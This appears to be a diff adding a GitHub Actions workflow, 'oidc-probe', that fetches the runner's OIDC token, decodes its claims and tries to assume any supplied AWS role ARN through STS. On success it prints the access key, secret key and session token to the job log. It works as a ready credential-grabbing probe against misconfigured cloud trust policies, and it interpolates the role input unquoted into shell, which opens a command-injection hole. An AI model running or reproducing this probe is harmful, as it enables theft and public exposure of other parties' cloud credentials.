@@ -1,0 +1,47 @@
+name: oidc-probe
+on:
+  workflow_dispatch:
+    inputs:
+      role:
+        description: 'AWS role arn to try (empty = just print OIDC claims)'
+        required: false
+        default: ''
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: whoami / oidc claims
+        run: |
+          echo "repo=$GITHUB_REPOSITORY ref=$GITHUB_REF"
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
+            TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+              "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value)
+            echo "$TOKEN" > /tmp/jwt
+            echo "--- JWT payload ---"
+            cut -d. -f2 /tmp/jwt | tr '_-' '/+' | base64 -d 2>/dev/null || true
+            echo
+          else
+            echo "no OIDC env (id-token permission missing)"
+          fi
+      - name: try assume role
+        if: ${{ inputs.role != '' }}
+        run: |
+          ROLE="${{ inputs.role }}"
+          echo "trying role: $ROLE"
+          TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value)
+          RESP=$(curl -sS "https://sts.amazonaws.com/?Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleSessionName=ghoidc&RoleArn=${ROLE}&WebIdentityToken=${TOKEN}")
+          echo "$RESP" | head -60
+          AK=$(echo "$RESP" | grep -oP '(?<=<AccessKeyId>)[^<]+' || true)
+          if [ -n "$AK" ]; then
+            echo "=== SUCCESS: got credentials ==="
+            echo "AKID=$AK"
+            echo "$RESP" | grep -oP '(?<=<SecretAccessKey>)[^<]+' | sed 's/^/SECRET=/'
+            echo "$RESP" | grep -oP '(?<=<SessionToken>)[^<]+' | sed 's/^/SESSION=/'
+          else
+            echo "=== FAILED (no AccessKeyId) ==="
+          fi
